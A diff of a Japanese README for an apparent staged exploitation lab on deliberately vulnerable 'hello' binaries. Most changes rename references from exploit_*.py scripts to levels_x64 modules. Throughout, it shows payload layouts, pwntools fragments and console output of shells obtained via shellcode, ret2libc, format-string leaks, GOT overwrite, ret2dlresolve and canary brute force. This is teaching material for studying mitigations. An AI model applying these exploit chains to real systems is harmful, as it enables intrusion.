@@ -22,20 +22,20 @@
 
 | Lv | 状況 | 有効な防御 | 難易度 | 結果 | 使うもの |
 | :---: | --- | --- | :---: | --- | --- |
-| [1](#レベル-1-緩和策なし--一撃で-binsh) | 緩和策を全部外す | なし | 易しい | シェルコードで一撃 | `exploit.py` |
-| [2](#レベル-2-aslr-を有効化--突破口-a) | ASLR を有効化（NX は無効のまま） | ASLR | 普通 | 固定 `jmp rsp` で回避 | `exploit_aslr.py` |
-| [3](#レベル-3-nx-も有効化--リークして-ret2libc) | NX も有効化 | NX・ASLR | 難しい | libc をリーク → ret2libc | `exploit_aslr.py --nx` |
-| [4](#レベル-4-デフォルト防御フル--リーク口が無いと詰む) | デフォルト防御フル（素の `hello`） | Canary・NX・PIE・ASLR | 到達不可 | **リーク口が無く乗っ取れない** | `exploit_default.py` |
-| [5](#レベル-5-リーク口が-1-つあると陥落書式文字列バグ) | 防御フル ＋ 書式文字列バグ | Canary・NX・PIE・ASLR | 普通〜難 | リーク → ret2libc で陥落 | `exploit_fmt.py` |
-| [6](#レベル-6-入力-api-を-read-にしただけでも陥落) | 防御フル ＋ 入力が `read()` | Canary・NX・PIE・ASLR | 普通〜難 | 書式バグ無しでも陥落 | `exploit_read.py` |
-| [7](#レベル-7-部分-relro-の-got-を書き換えるaarch64-の-lv15-と対) | 防御フル ＋ **部分 RELRO** | Canary・NX・PIE・ASLR・RELRO=partial | 難しい | `printf@got` を `system` に | `exploit_fmt_lazy.py` |
-| [8](#レベル-8-s-で任意の場所を読むaarch64-の-lv19-と対) | 防御フル ＋ 書式文字列バグ（読み出し側） | Canary・NX・PIE・ASLR・Full RELRO | 難しい | GOT を読んで libc を特定 | `exploit_fmt_read.py` |
-| [9](#レベル-9-静的リンクlibc-無しで-syscall-を直に組むaarch64-の-lv20-と対) | **静的リンク**（libc.so が無い） | NX・No PIE（libc リーク不可） | 難しい | syscall を直に組んで execve | `exploit_static.py` |
-| [10](#レベル-10-保存-rbp-を壊して-leave-ret-でピボットaarch64-の-lv16-と対) | 保存 RIP に届かない（`read` が 72 バイト） | NX・No PIE | 難しい | rbp を壊して .bss へピボット | `exploit_pivot.py` |
-| [11](#レベル-11-ret2dlresolve-で-libc-を漏らさず-system-を呼ぶaarch64-の-lv21-と対) | 部分 RELRO ＋ リーク一切なし | NX・No PIE・Partial RELRO | 最難 | 動的リンカに `system` を解決させる | `exploit_dl.py` |
-| [12](#レベル-12-fork-サーバで-canary-を1バイトずつ総当たりaarch64-の-lv13-と対) | 防御フル ＋ fork サーバ | Canary・NX・PIE・ASLR | 普通 | 落ちる/落ちないの1ビットで総当たり | `exploit_fork.py` |
-| [13](#レベル-13-pie-の下位2バイトだけ書き換えるaarch64-の-lv18-と対) | PIE 有効（canary なし） | NX・PIE・ASLR | 難しい | 戻り先の下位2バイトだけ書き換え | `exploit_pie.py` |
-| [番外](#番外編その他のパターン) | ret2win / 正しい修正 / グローバル変数 / `gets` | さまざま | — | さまざま | `exploit_win.py` ほか |
+| [1](#レベル-1-緩和策なし--一撃で-binsh) | 緩和策を全部外す | なし | 易しい | シェルコードで一撃 | `levels_x64/shellcode.py` |
+| [2](#レベル-2-aslr-を有効化--突破口-a) | ASLR を有効化（NX は無効のまま） | ASLR | 普通 | 固定 `jmp rsp` で回避 | `levels_x64/aslr.py` |
+| [3](#レベル-3-nx-も有効化--リークして-ret2libc) | NX も有効化 | NX・ASLR | 難しい | libc をリーク → ret2libc | `exploit_x64.py --level Lv3` |
+| [4](#レベル-4-デフォルト防御フル--リーク口が無いと詰む) | デフォルト防御フル（素の `hello`） | Canary・NX・PIE・ASLR | 到達不可 | **リーク口が無く乗っ取れない** | `levels_x64/default.py` |
+| [5](#レベル-5-リーク口が-1-つあると陥落書式文字列バグ) | 防御フル ＋ 書式文字列バグ | Canary・NX・PIE・ASLR | 普通〜難 | リーク → ret2libc で陥落 | `levels_x64/fmt.py` |
+| [6](#レベル-6-入力-api-を-read-にしただけでも陥落) | 防御フル ＋ 入力が `read()` | Canary・NX・PIE・ASLR | 普通〜難 | 書式バグ無しでも陥落 | `levels_x64/read.py` |
+| [7](#レベル-7-部分-relro-の-got-を書き換えるaarch64-の-lv15-と対) | 防御フル ＋ **部分 RELRO** | Canary・NX・PIE・ASLR・RELRO=partial | 難しい | `printf@got` を `system` に | `levels_x64/fmt_lazy.py` |
+| [8](#レベル-8-s-で任意の場所を読むaarch64-の-lv19-と対) | 防御フル ＋ 書式文字列バグ（読み出し側） | Canary・NX・PIE・ASLR・Full RELRO | 難しい | GOT を読んで libc を特定 | `levels_x64/fmt_read.py` |
+| [9](#レベル-9-静的リンクlibc-無しで-syscall-を直に組むaarch64-の-lv20-と対) | **静的リンク**（libc.so が無い） | NX・No PIE（libc リーク不可） | 難しい | syscall を直に組んで execve | `levels_x64/static.py` |
+| [10](#レベル-10-保存-rbp-を壊して-leave-ret-でピボットaarch64-の-lv16-と対) | 保存 RIP に届かない（`read` が 72 バイト） | NX・No PIE | 難しい | rbp を壊して .bss へピボット | `levels_x64/pivot.py` |
+| [11](#レベル-11-ret2dlresolve-で-libc-を漏らさず-system-を呼ぶaarch64-の-lv21-と対) | 部分 RELRO ＋ リーク一切なし | NX・No PIE・Partial RELRO | 最難 | 動的リンカに `system` を解決させる | `levels_x64/dl.py` |
+| [12](#レベル-12-fork-サーバで-canary-を1バイトずつ総当たりaarch64-の-lv13-と対) | 防御フル ＋ fork サーバ | Canary・NX・PIE・ASLR | 普通 | 落ちる/落ちないの1ビットで総当たり | `levels_x64/fork.py` |
+| [13](#レベル-13-pie-の下位2バイトだけ書き換えるaarch64-の-lv18-と対) | PIE 有効（canary なし） | NX・PIE・ASLR | 難しい | 戻り先の下位2バイトだけ書き換え | `levels_x64/pie.py` |
+| [番外](#番外編その他のパターン) | ret2win / 正しい修正 / グローバル変数 / `gets` | さまざま | — | さまざま | `levels_x64/win.py` ほか |
 
 💡 **「脆弱な `scanf` は本当に脆弱なのか？」への答えを先に**: `scanf` のバッファオーバーフローは確かに本物の脆弱性です。
 ただし **「どれだけ危険か」** は、緩和策（カナリア / NX / PIE / ASLR / RELRO）と入出力の作り込み次第で**桁違いに変わります**。
@@ -49,7 +49,7 @@
 ## いまの状態（aarch64 と x64）
 
 - **AArch64（ネイティブ）**: Lv1〜Lv21 の21段階が ALL PASS。`make verify` が clean build から全部回す。確率要素のある段階は各10回で 10/10
-- **x86_64（qemu 越し）**: `make x64` で `x64/` にクロスビルドし、`./verify_x64.sh` で Lv2〜Lv7・Lv1b（mprotect 版）・SROP（`exploit_srop.py`、終了コード 42）・Lv15（部分 RELRO の GOT 書き換え）・Lv19（`%s` の任意読み出し）・Lv20（静的リンクで syscall 直叩き）・Lv16（`leave; ret` のピボット）・Lv21（ret2dlresolve）・Lv13（fork の canary 総当たり）・Lv18（PIE の下位2バイト書き換え）が PASS。Lv1（`-z execstack`）だけは qemu の制約で SKIP
+- **x86_64（qemu 越し）**: `make x64` で `x64/` にクロスビルドし、`./verify_x64.sh` で Lv2〜Lv7・Lv1b（mprotect 版）・SROP（`levels_x64/srop.py`、終了コード 42）・Lv15（部分 RELRO の GOT 書き換え）・Lv19（`%s` の任意読み出し）・Lv20（静的リンクで syscall 直叩き）・Lv16（`leave; ret` のピボット）・Lv21（ret2dlresolve）・Lv13（fork の canary 総当たり）・Lv18（PIE の下位2バイト書き換え）が PASS。Lv1（`-z execstack`）だけは qemu の制約で SKIP
 - **まとめて回す**: `make verify-all`
 - qemu 越しの検証をどこまで信用するかは [付録D.5](#d5-qemu-越しの検証をどこまで信用するか) に実測つきでまとめた
 
@@ -433,9 +433,9 @@ NX が無効なので、buf に置いたシェルコードを実行できます�
 
 ポイントは「**シェルコードの絶対アドレスを知らなくていい**」こと。`ret` が動かした RSP をそのまま飛び先にするので、ASLR でスタックがどこに来ても当たります。
 
-#### ③ `exploit.py` で `/bin/sh` を起動
+#### ③ `levels_x64/shellcode.py` で `/bin/sh` を起動
 
-[`exploit.py`](./exploit.py) が組み立てを全部やってくれます（要点）。
+[`levels_x64/shellcode.py`](./levels_x64/shellcode.py) が組み立てを全部やってくれます（要点）。
 
 ```python
 io = process("./hello_vuln", aslr=False)   # レベル1は検証簡略化のため ASLR 無効
@@ -448,7 +448,7 @@ io.sendline(payload); io.shutdown("send")
 ```
 
 ```console
-$ python3 exploit.py
+$ ./exploit_x64.py --level Lv1
 [*] jmp rsp   = 0x1555552de5aa
 [+] 起動した /bin/sh の出力:
     uid=1000(takano32) gid=1000(takano32) groups=1000(takano32),4(adm),...
@@ -471,7 +471,7 @@ $ python3 exploit.py
 
 レベル1は `aslr=False` でズルをしていました。**ASLR を有効（`randomize_va_space=2`）のまま**やってみます。
 
-`hello` には実は**深刻な手詰まり**があります（`exploit_aslr.py` 実行中に確認できます）。
+`hello` には実は**深刻な手詰まり**があります（`levels_x64/aslr.py` 実行中に確認できます）。
 
 1. **リーク口が無い** … echo は自分の入力を返すだけ。アドレスは漏れない。
 2. **引数ガジェットがほぼ無い** … `pop rdi` すら無い（`pop rbp` 程度）。
@@ -487,7 +487,7 @@ $ python3 exploit.py
 $ make hello_vuln_aslr     # hello.c + gadgets.S を no-pie / execstack でリンク
 $ cat /proc/sys/kernel/randomize_va_space   # ← 2 のまま（ASLR 有効）
 2
-$ python3 exploit_aslr.py
+$ ./exploit_x64.py --level Lv2
 [*] jmp rsp (fixed) = 0x401184
 [+] ASLR 有効のまま起動した /bin/sh の出力:
     uid=1000(takano32) ... / atom / PWNED_WITH_ASLR_ON
@@ -517,10 +517,10 @@ $ checksec --file=./hello_vuln_nx     # NX enabled / No canary / No PIE
 ```
 
 `puts(puts@got)` の出力から `libc_base = leak − libc.sym.puts` を計算できます。
-[`exploit_aslr.py --leak`](./exploit_aslr.py) で、ASLR 有効のままリークが毎回成立することを確認できます。
+[`exploit_x64.py --level Lv2`](./levels_x64/aslr.py) で、ASLR 有効のままリークが毎回成立することを確認できます。
 
 ```console
-$ python3 exploit_aslr.py --leak
+$ ./exploit_x64.py --level Lv2
 [+] leaked puts = 0x7c94cba8eb40
 [+] libc base   = 0x7c94cb400000  (page-aligned: True)
 ```
@@ -546,7 +546,7 @@ ret2libc は「①リーク → ②リーク値で組んだチェーンを送る
   - **越え方**：スタックをほぼ使わない **`execve("/bin/sh")` の直接 syscall** にする。
 
 ```console
-$ python3 exploit_aslr.py --nx
+$ ./exploit_x64.py --level Lv3
 [+] libc base = 0x7f127ea00000
 [+] NX+ASLR 両有効のまま取得した /bin/sh の出力:
     $ uid=1000(takano32) ... / atom / PWNED_NX_AND_ASLR
@@ -563,13 +563,13 @@ $ python3 exploit_aslr.py --nx
 ### レベル 4: デフォルト防御フル → リーク口が無いと詰む
 
 ここまでは緩和策を外したり `gadgets.S` で補ったりしてきました。では**何も外さない素の `hello`**（`cc -Wall`、防御フル＋ASLR）はどうか。
-[`exploit_default.py`](./exploit_default.py) で突こうとすると、**2 つの独立した壁**で乗っ取りに届きません。
+[`levels_x64/default.py`](./levels_x64/default.py) で突こうとすると、**2 つの独立した壁**で乗っ取りに届きません。
 
 **壁1：カナリアが検知して abort**。`buf` からリターンアドレスまで 280 バイト、間にカナリア（264 バイト目、最下位バイトは常に `0x00`）。
 必ずカナリアを壊すので `__stack_chk_fail` で落ちます。
 
 ```console
-$ python3 exploit_default.py
+$ ./exploit_x64.py --level Lv4
 [1] 400 バイト入力の結果:
     stderr : *** stack smashing detected ***: terminated
     終了    : signal 6 (6=SIGABRT)
@@ -614,7 +614,7 @@ printf("%s\n", buf);   // 安全版（hello.c）：buf は引数
 printf(buf);           // この版（hello_fmt.c）：buf 自身が書式文字列 ＝ 書式文字列バグ
 ```
 
-ビルドは**デフォルトのまま**（防御フル）。それでも [`exploit_fmt.py`](./exploit_fmt.py) は、この 1 個のリーク口を起点に全防御を崩します。
+ビルドは**デフォルトのまま**（防御フル）。それでも [`levels_x64/fmt.py`](./levels_x64/fmt.py) は、この 1 個のリーク口を起点に全防御を崩します。
 
 `%N$p` は「スタックの N 番目の値を 16 進で表示せよ」という意味。これでスタックの中身を覗き見できます:
 
@@ -645,7 +645,7 @@ printf(buf);           // この版（hello_fmt.c）：buf 自身が書式文字
 ```
 
 ```console
-$ make hello_fmt && python3 exploit_fmt.py     # cc -Wall（防御フル）
+$ make hello_fmt && ./exploit_x64.py --level Lv5     # cc -Wall（防御フル）
 [+] leaked canary = 0x2e948795c5372b00
 [+] libc base     = 0x7fe22b000000
 [+] デフォルト防御フル(Canary/NX/PIE/Full RELRO/ASLR)を破って得たシェル:
@@ -672,10 +672,10 @@ read(0, buf, 512);    // hello_read.c：NUL 終端しない（生バイトをそ
 出力は `hello.c` と同じ**安全な** `printf("%s\n", buf)` のまま。それでも `read` は NUL 終端しないため、
 buf の末尾に NUL を置かずに溢れさせると `printf("%s")` がカナリア上位 7 バイトやリターンアドレス（＝libc 内の番地）まで読み出して漏らします。
 （具体的な仕組みはレベル4の「`scanf` と `read` の対比図」を参照。）
-[`exploit_read.py`](./exploit_read.py) は、これでカナリアと libc をリークし ret2libc します。
+[`levels_x64/read.py`](./levels_x64/read.py) は、これでカナリアと libc をリークし ret2libc します。
 
 ```console
-$ make hello_read && python3 exploit_read.py
+$ make hello_read && ./exploit_x64.py --level Lv6
 [+] leaked canary = 0x294d5f9aae3d4800
 [+] libc base     = 0x781991e00000
 [+] 書式文字列バグ無し・read() の非 NUL 終端だけでデフォルト防御フルを破ったシェル:
@@ -706,7 +706,7 @@ $ checksec --file=x64/hello_fmt_lazy --output=json   # "relro":"partial"
 書き込みは `%hn` を4回（`system` は 6 バイト値なので 2 バイトずつ）。ポインタは書式文字列の後ろに 8 バイトずつ並べ、`buf+96` が 18〜21 番に対応します。アドレスは上位に `0x00` を含みますが、**引数は書式文字列の解析ではなくスタックから読まれる**ので、`0x00` で書式が終わっても後ろのポインタは引数として生きています（書式指定子は全部 `0x00` より前に置く）。
 
 ```console
-$ python3 exploit_fmt_lazy.py
+$ ./exploit_x64.py --level Lv15
 pie=0x555555556000 libc=0xe64262a00000 printf@got=0x55555555a010 system=0xe64262a5c560 (attempt 1, payload=128B)
 GOT_OVERWRITE_LV15
 uid=1001(takano32) gid=1001(takano32) groups=...
@@ -717,7 +717,7 @@ uid=1001(takano32) gid=1001(takano32) groups=...
 **対照実験（1フラグ差）。** 「Partial RELRO だから通った」を言い切るために、まったく同じペイロードを Full RELRO 版の `hello_fmt` に撃ちます。GOT が読み取り専用ページなので `%hn` の書き込みが SIGSEGV になり、シェルは取れません。
 
 ```console
-$ python3 exploit_fmt_lazy.py
+$ ./exploit_x64.py --level Lv15
 ... （Partial RELRO 版でシェル）
 [対照] full RELRO に同じペイロード: rc=-11 シェル取得=しない
 CONTROL_FULL_RELRO_BLOCKS_WRITE
@@ -740,7 +740,7 @@ CONTROL_FULL_RELRO_BLOCKS_WRITE
 3. libc の先頭を読んで `\x7fELF` を確認する（それらしい値で終わらせない自己検証）
 
 ```console
-$ python3 exploit_fmt_read.py
+$ ./exploit_x64.py --level Lv19
   printf@got=0x555555559fc8 は 0 バイトしか読めない
 pie=0x555555556000 putchar@got=0x555555559fb8 -> 0xeaeb6ec90e80 libc=0xeaeb6ec00000
 libc 先頭 4 バイト: b'\x7fELF' (attempt 1)
@@ -768,7 +768,7 @@ chain: pop rdi | "/bin/sh" | pop rsi | argv | pop rdx | 0 | pop rax | 59 | sysca
 `gadgets.S` に `/bin/sh` と argv 配列を `.data` に置いてある（`-no-pie` なので絶対アドレスで埋め込まれる）。
 
 ```console
-$ python3 exploit_static.py
+$ ./exploit_x64.py --level Lv20
 main=0x4017c5 binsh=0x4b00d0 argv=0x4b00f8 syscall=0x401825 payload=352B
 uid=1001(takano32) gid=1001(takano32) groups=...
 STATIC_X64_OK
@@ -795,7 +795,7 @@ middle の leave : rsp ← rbp(= stage)。pop rbp で stage[0:8]、ret で stage
 1回目は `main` の `read(0, stage, 512)` が受けて .bss に2段目を置き、2回目は `vuln` の `read(0, buf, 72)`。
 
 ```console
-$ python3 exploit_pivot.py
+$ ./exploit_x64.py --level Lv16
 stage=0x4040b0 vuln=0x401136 middle=0x401167 syscall=0x4011c4
 uid=1001(takano32) gid=1001(takano32) groups=...
 PIVOT_X64_OK
@@ -815,7 +815,7 @@ PIVOT_LV16
 3. コマンド文字列は `system` の第1引数として RDI に置く（`gadgets.S` の `pop rdi; ret`）
 
 ```console
-$ python3 exploit_dl.py
+$ ./exploit_x64.py --level Lv21
 stage=0x4040b0 plt0=0x401020 chain=32B payload=296B dl_payload=98B
 uid=1001(takano32) gid=1001(takano32) groups=...
 DLRESOLVE_X64_OK
@@ -837,7 +837,7 @@ DLRESOLVE_LV21
 - 最後に「回収した値で通る」と「わざと間違えると `SIGABRT`」の両方を確かめる（対照実験）
 
 ```console
-$ python3 exploit_fork.py
+$ ./exploit_x64.py --level Lv13
 canary=00995183a74a8e01 試行=[154, 82, 132, 168, 75, 143, 2] 合計=756 fork=756
 回収した値で通す=True / わざと間違えると SIGABRT=True fork=758
 FORK_CANARY_LV13
@@ -860,7 +860,7 @@ payload = b"A" * 72 + p16((候補 + win) & 0xffff)
 - しかもベースはプロセスごとに変わる。実測（ubuntu-26.04 ネイティブ）では **20 回で 11 通り**。起動し直しながら総当たりすると候補が毎回ずれるので、題材を fork サーバにしてある。子は親のベースを引き継ぐので、**同じベースのまま** 16 通りを順に試せる（外れた子は SIGSEGV で死ぬだけ）
 
 ```console
-$ python3 exploit_pie.py
+$ ./exploit_x64.py --level Lv18
 win のオフセット = 0x1249（下位 16 ビット = 0x1249）
 ベースの下位 16 ビット: ['0x6000']（1 通り）
 → ベースはプロセスごとに変わるので、fork サーバで同じベースのまま候補を試す
@@ -879,13 +879,13 @@ PIE_PARTIAL_LV18
 
 | パターン | 違い | 結果 |
 | --- | --- | --- |
-| [`hello_win.c`](./hello_win.c) | `system("/bin/sh")` を呼ぶバックドア `win()` を追加（カナリア/PIE 無効でビルド） | **ret2win**：リターンアドレスを `win` に向けるだけ。`exploit_win.py` で対話シェル |
+| [`hello_win.c`](./hello_win.c) | `system("/bin/sh")` を呼ぶバックドア `win()` を追加（カナリア/PIE 無効でビルド） | **ret2win**：リターンアドレスを `win` に向けるだけ。`levels_x64/win.py` で対話シェル |
 | [`hello_safe.c`](./hello_safe.c) | `scanf("%s")` → `scanf("%255s")`（正しい修正） | 5000 バイト入れても切り詰められ、**溢れない**（防御成功） |
 | [`hello_global.c`](./hello_global.c) | `buf` をグローバル(.bss)に移動 | カナリアは**スタックの配列専用**なので付かない。溢れても `stack smashing` ではなく **SIGSEGV** |
 | `gets(buf)` | 危険関数 `gets` を使いたい | **GCC 15 / C23 がコンパイル拒否**（言語側で根絶済み） |
 
 ```console
-$ make hello_win && python3 exploit_win.py
+$ make hello_win && ./exploit_x64.py --level Lv7
 [+] ... PWNED_RET2WIN / uid=... / SHELL_VIA_RET2WIN / win() 到達 & シェル: True
 
 $ python3 -c 'print("A"*5000)' | ./hello_safe     # → 正常終了（溢れない）
@@ -1298,7 +1298,7 @@ reloc_arg = 3 * (&GOT[n] - &GOT[2]) - 24
 | SROP（x64 は[付録D.6](#d6-x64-の-srop-段階qemu-越しに通した)） | Lv14 | `hello_aarch64_big` | SROP で全レジスタ復元 → execve |
 | [Lv7](#レベル-7-部分-relro-の-got-を書き換えるaarch64-の-lv15-と対) | Lv15 | `hello_aarch64_fmt_lazy` / `hello_fmt_lazy` | 部分 RELRO の `printf@got` を `system` に（両アーキで実測） |
 | [Lv10](#レベル-10-保存-rbp-を壊して-leave-ret-でピボットaarch64-の-lv16-と対) | Lv16 | `hello_aarch64_pivot` / `hello_pivot` | x29（rbp）を壊して sp をピボット（x64 は `leave; ret`） |
-| 番外（Lv1b `exploit_mprotect.py`） | Lv17 | `hello_aarch64_read` | `mprotect` で NX を外してスタック実行（qemu 越しでも見えるので Lv1 の代替にした段階） |
+| 番外（Lv1b `levels_x64/mprotect.py`） | Lv17 | `hello_aarch64_read` | `mprotect` で NX を外してスタック実行（qemu 越しでも見えるので Lv1 の代替にした段階） |
 | [Lv13](#レベル-13-pie-の下位2バイトだけ書き換えるaarch64-の-lv18-と対) | Lv18 | `hello_aarch64_piebrute` / `hello_pie` | 戻り先の下位 2 バイトだけ書き換える（両アーキとも fork サーバで同一ベースのまま総当たり。qemu はベース固定なので 1 通りで当たる） |
 | [Lv8](#レベル-8-s-で任意の場所を読むaarch64-の-lv19-と対) | Lv19 | `hello_aarch64_fmt` / `hello_fmt` | `%17$s`（x64 は `%18$s`）で任意のアドレスを読む |
 | [Lv9](#レベル-9-静的リンクlibc-無しで-syscall-を直に組むaarch64-の-lv20-と対) | Lv20 | `hello_aarch64_static` / `hello_static` | 静的リンクで libc 無し・syscall 直叩き（両アーキで実測） |
@@ -1350,13 +1350,13 @@ PIE: n=8 ユニーク=1 ページ換算レンジ=0 （約 2^0） 低位12ビッ�
 
 | バイナリ | `hello.c` との違い | 有効な防御 | リーク口 | 結果（実測） | PoC |
 | --- | --- | --- | :---: | --- | --- |
-| `hello_vuln` | 緩和策を外しただけ | なし | — | シェルコードで一撃 | `exploit.py` |
-| `hello_vuln_aslr` | ＋ `gadgets.S` | ASLR | — | 固定 `jmp rsp` で起動 | `exploit_aslr.py` |
-| `hello_vuln_nx` | ＋ `gadgets.S` | NX・ASLR | — | リーク→read→execve で対話シェル | `exploit_aslr.py --nx` |
-| **`hello`** | 素のまま | Canary・NX・PIE・ASLR | なし | **乗っ取り不可**（abort 止まり） | `exploit_default.py` |
-| `hello_fmt` | `printf(buf)`（書式文字列バグ） | Canary・NX・PIE・ASLR | あり | リーク→ret2libc で対話シェル | `exploit_fmt.py` |
-| `hello_read` | 入力が `read()` | Canary・NX・PIE・ASLR | あり | 書式バグ無しでもリーク→ret2libc | `exploit_read.py` |
-| `hello_win` | バックドア `win()` | NX・ASLR | — | ret2win（リーク不要） | `exploit_win.py` |
+| `hello_vuln` | 緩和策を外しただけ | なし | — | シェルコードで一撃 | `levels_x64/shellcode.py` |
+| `hello_vuln_aslr` | ＋ `gadgets.S` | ASLR | — | 固定 `jmp rsp` で起動 | `levels_x64/aslr.py` |
+| `hello_vuln_nx` | ＋ `gadgets.S` | NX・ASLR | — | リーク→read→execve で対話シェル | `exploit_x64.py --level Lv3` |
+| **`hello`** | 素のまま | Canary・NX・PIE・ASLR | なし | **乗っ取り不可**（abort 止まり） | `levels_x64/default.py` |
+| `hello_fmt` | `printf(buf)`（書式文字列バグ） | Canary・NX・PIE・ASLR | あり | リーク→ret2libc で対話シェル | `levels_x64/fmt.py` |
+| `hello_read` | 入力が `read()` | Canary・NX・PIE・ASLR | あり | 書式バグ無しでもリーク→ret2libc | `levels_x64/read.py` |
+| `hello_win` | バックドア `win()` | NX・ASLR | — | ret2win（リーク不要） | `levels_x64/win.py` |
 | `hello_safe` | `scanf("%255s")` | Canary・NX・PIE・ASLR | — | **そもそも溢れない（防御成功）** | — |
 | `hello_global` | `buf` がグローバル | NX・PIE・ASLR | なし | カナリア対象外 → SIGSEGV | — |
 | `gets` | `gets(buf)` | — | — | コンパイル不可（C23 が拒否） | — |
@@ -1446,18 +1446,18 @@ $ make                 # hello（防御フル・通常ビルド）
 $ ./hello              # 標準入力を echo するだけ
 
 # レベル1〜3（緩和策を段階的に有効化）
-$ make hello_vuln      && python3 exploit.py            # L1: 緩和策なし
-$ make hello_vuln_aslr && python3 exploit_aslr.py       # L2: ASLR 有効（突破口A）
-$ python3 exploit_aslr.py --leak                        #     libc リークだけ確認
-$ make hello_vuln_nx   && python3 exploit_aslr.py --nx  # L3: NX も有効（対話シェル）
+$ make hello_vuln      && ./exploit_x64.py --level Lv1            # L1: 緩和策なし
+$ make hello_vuln_aslr && ./exploit_x64.py --level Lv2       # L2: ASLR 有効（突破口A）
+$ ./exploit_x64.py --level Lv2                        #     libc リークだけ確認
+$ make hello_vuln_nx   && ./exploit_x64.py --level Lv3  # L3: NX も有効（対話シェル）
 
 # レベル4〜6（デフォルト防御フル）
-$ python3 exploit_default.py                            # L4: リーク口が無く不可
-$ make hello_fmt  && python3 exploit_fmt.py             # L5: 書式文字列バグ→陥落
-$ make hello_read && python3 exploit_read.py            # L6: read() →陥落
+$ ./exploit_x64.py --level Lv4                            # L4: リーク口が無く不可
+$ make hello_fmt  && ./exploit_x64.py --level Lv5             # L5: 書式文字列バグ→陥落
+$ make hello_read && ./exploit_x64.py --level Lv6            # L6: read() →陥落
 
 # 番外
-$ make hello_win && python3 exploit_win.py              # ret2win
+$ make hello_win && ./exploit_x64.py --level Lv7              # ret2win
 $ make variants                                         # 検証用を一括ビルド
 $ python3 -c 'print("A"*5000)' | ./hello_safe           # 溢れない（正常終了）
 $ python3 -c 'print("A"*5000)' | ./hello_global         # SIGSEGV
@@ -1474,7 +1474,7 @@ $ make verify-all                       # aarch64 ネイティブ＋x64（この
 $ make test                             # 切り出した部品の pytest（fmtpayload など）
 $ make lint                             # shellcheck・Python 構文・README の内部リンク
 $ make lv LV=12                         # aarch64 の単段階
-$ make x64lv S=exploit_pie.py           # x64 の単段階
+$ make x64lv LV=Lv18                   # x64 の単段階
 $ /usr/bin/python3 exploit_aarch64.py --list     # 段階と題材・緩和策の一覧
 $ /usr/bin/python3 entropy.py --arch x64 --n 50  # ベースの下位16ビットが何通りか
 ```
@@ -1492,14 +1492,17 @@ $ /usr/bin/python3 entropy.py --arch x64 --n 50  # ベースの下位16ビット
 - `hello_global.c` … `buf` をグローバルに（カナリア非対象）。
 - `gadgets.S` … `hello.c` に無い ROP ガジェット（`pop rdi/rsi/rax/rdx/rsp` / `jmp rsp` / `syscall`）を供給。
 
-攻略スクリプト:
+攻略スクリプト（x64 の入口は `exploit_x64.py`。段階の実装は `levels_x64/`）:
 
-- `exploit.py` … L1。`jmp rsp` ＋ シェルコード（ASLR 無効）。
-- `exploit_aslr.py` … ASLR 有効。既定=突破口A（固定 `jmp rsp`）、`--leak`=libc リーク、`--nx`=NX も有効（リーク→生 read→execve syscall で対話シェル）。
-- `exploit_default.py` … L4。素の `hello` がカナリア abort ＆リーク不能で乗っ取れないことを実測。
-- `exploit_fmt.py` … L5。書式文字列リーク（カナリア+libc）→ ret2libc。
-- `exploit_read.py` … L6。`read` の非 NUL 終端リーク（カナリア+libc）→ ret2libc。
-- `exploit_win.py` … バックドア `win()` への ret2win（16B 整列の `ret` 付き）。
+- `exploit_x64.py` … `--level Lv15` / `--all` / `--list` / `--verbose`。段階の実装は `levels_x64/` から遅延 import する
+- `levels_x64/` … 段階ごとの実装（旧 `exploit_*.py`）。`common.py` が pty の対話補助・`/proc/<pid>/maps` からのベース取得・qemu 越しの起動をまとめ、各モジュールは `from .common import *` で使う。`registry.py` が「段階 →（モジュール・判定マーカー・説明）」の表
+
+- `levels_x64/shellcode.py` … L1。`jmp rsp` ＋ シェルコード（ASLR 無効）。
+- `levels_x64/aslr.py` … ASLR 有効。既定=突破口A（固定 `jmp rsp`）、`--leak`=libc リーク、`--nx`=NX も有効（リーク→生 read→execve syscall で対話シェル）。
+- `levels_x64/default.py` … L4。素の `hello` がカナリア abort ＆リーク不能で乗っ取れないことを実測。
+- `levels_x64/fmt.py` … L5。書式文字列リーク（カナリア+libc）→ ret2libc。
+- `levels_x64/read.py` … L6。`read` の非 NUL 終端リーク（カナリア+libc）→ ret2libc。
+- `levels_x64/win.py` … バックドア `win()` への ret2win（16B 整列の `ret` 付き）。
 
 AArch64 版（5 章）:
 
@@ -1516,14 +1519,14 @@ AArch64 版（5 章）:
 - `verify.sh` … `make verify` の実体。clean build から全段階を検証する。
 - `x64qemu.py` … x86_64 の題材を qemu-user 越しに起動するヘルパー（`setarch -R`、ゲスト libc のベース取得）。
 - `hello_srop.c` … x64 の SROP 用題材（`read(0, buf, 2048)`、NX 有効・No PIE・カナリア無し）。
-- `exploit_srop.py` … x64 の SROP。自作の sigframe で全レジスタを復元して `exit(42)`（`cs`/`ss` とフレーム位置が要点）。
-- `exploit_fmt_lazy.py` … x64 の Lv15（レベル7）。部分 RELRO の `printf@got` を `system` に差し替える。`hello_fmt_lazy` は `hello_fmt.c` を `-Wl,-z,relro,-z,lazy` でビルドしただけの変種。
-- `exploit_fmt_read.py` … x64 の Lv19（レベル8）。`%s` で GOT を読んで libc のベースを出し、libc 先頭の `\x7fELF` で自己検証する。
-- `hello_pie.c` / `exploit_pie.py` … x64 の Lv18（レベル13）。fork サーバで PIE の戻り先を下位 2 バイトだけ書き換える（保存 RIP は buf+72、入力は「長さ2バイト＋本体」）。
-- `hello_fork.c` / `exploit_fork.py` … x64 の Lv13（レベル12）。fork サーバで canary を1バイトずつ総当たり（buf→canary は 72 バイト）。
-- `hello_dl.c` / `exploit_dl.py` … x64 の Lv21（レベル11）。No PIE + Partial RELRO で ret2dlresolve。`-fcf-protection=none` で `.plt.sec` を消すのが前提。
-- `hello_pivot.c` / `exploit_pivot.py` … x64 の Lv16（レベル10）。保存 rbp を .bss の stage に向け、`middle` の `leave; ret` で sp を移す（保存 RIP には届かない設定）。
-- `hello_static.c` / `exploit_static.py` … x64 の Lv20（レベル9）。`-static -no-pie` で libc.so を無くし、`gadgets.S` の `pop rdi/rsi/rdx/rax` + `syscall` で `execve("/bin/sh", ["-c", …])` を直に組む。
+- `levels_x64/srop.py` … x64 の SROP。自作の sigframe で全レジスタを復元して `exit(42)`（`cs`/`ss` とフレーム位置が要点）。
+- `levels_x64/fmt_lazy.py` … x64 の Lv15（レベル7）。部分 RELRO の `printf@got` を `system` に差し替える。`hello_fmt_lazy` は `hello_fmt.c` を `-Wl,-z,relro,-z,lazy` でビルドしただけの変種。
